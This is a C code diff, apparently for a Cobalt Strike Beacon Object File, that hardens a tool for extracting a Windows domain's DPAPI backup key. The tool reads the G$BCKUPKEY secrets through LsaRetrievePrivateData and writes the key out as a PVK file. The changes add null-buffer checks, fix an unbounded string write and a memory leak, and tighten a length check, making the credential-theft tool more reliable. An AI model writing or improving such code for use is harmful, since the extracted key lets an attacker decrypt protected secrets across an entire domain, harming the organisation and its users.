@@ -110,7 +110,7 @@ void go(char* args, int args_len) {
     status = LsaRetrievePrivateData(hPolicy, &lusPreferred, &pPreferredData);
 #endif
 
-    if (status != 0 || !pPreferredData || pPreferredData->Length < 16) {
+    if (status != 0 || !pPreferredData || !pPreferredData->Buffer || pPreferredData->Length < 16) {
         BeaconPrintf(CALLBACK_ERROR, "[!] Could not retrieve BCKUPKEY_PREFERRED: 0x%08x\n", status);
 #ifdef BOF
         ADVAPI32$LsaClose(hPolicy);
@@ -138,7 +138,10 @@ void go(char* args, int args_len) {
 
     /* Step 2: Retrieve the actual backup key using the GUID */
     wchar_t key_name[128];
-    swprintf(key_name, L"G$BCKUPKEY_%s", guid_str ? utf8_to_wide(guid_str) : L"?");
+    wchar_t* wguid = guid_str ? utf8_to_wide(guid_str) : NULL;
+    _snwprintf(key_name, 127, L"G$BCKUPKEY_%s", wguid ? wguid : L"?");
+    key_name[127] = L'\0';
+    if (wguid) intFree(wguid);
 
     LSA_UNICODE_STRING lusKeyName;
     lusKeyName.Buffer = key_name;
@@ -153,7 +156,7 @@ void go(char* args, int args_len) {
     status = LsaRetrievePrivateData(hPolicy, &lusKeyName, &pKeyData);
 #endif
 
-    if (status != 0 || !pKeyData || pKeyData->Length == 0) {
+    if (status != 0 || !pKeyData || !pKeyData->Buffer || pKeyData->Length == 0) {
         BeaconPrintf(CALLBACK_ERROR, "[!] Could not retrieve backup key data: 0x%08x\n", status);
 #ifdef BOF
         ADVAPI32$LsaClose(hPolicy);
@@ -188,7 +191,7 @@ void go(char* args, int args_len) {
         DWORD version = *(DWORD*)(key_bytes + 0);
         DWORD pk_len = *(DWORD*)(key_bytes + 8);
 
-        if (version == 2 && pk_len > 0 && (int)(12 + pk_len) <= key_len) {
+        if (version == 2 && pk_len > 0 && pk_len <= (DWORD)(key_len - 12)) {
             BYTE* pk_data = key_bytes + 12;
 
             /* Build PVK file */
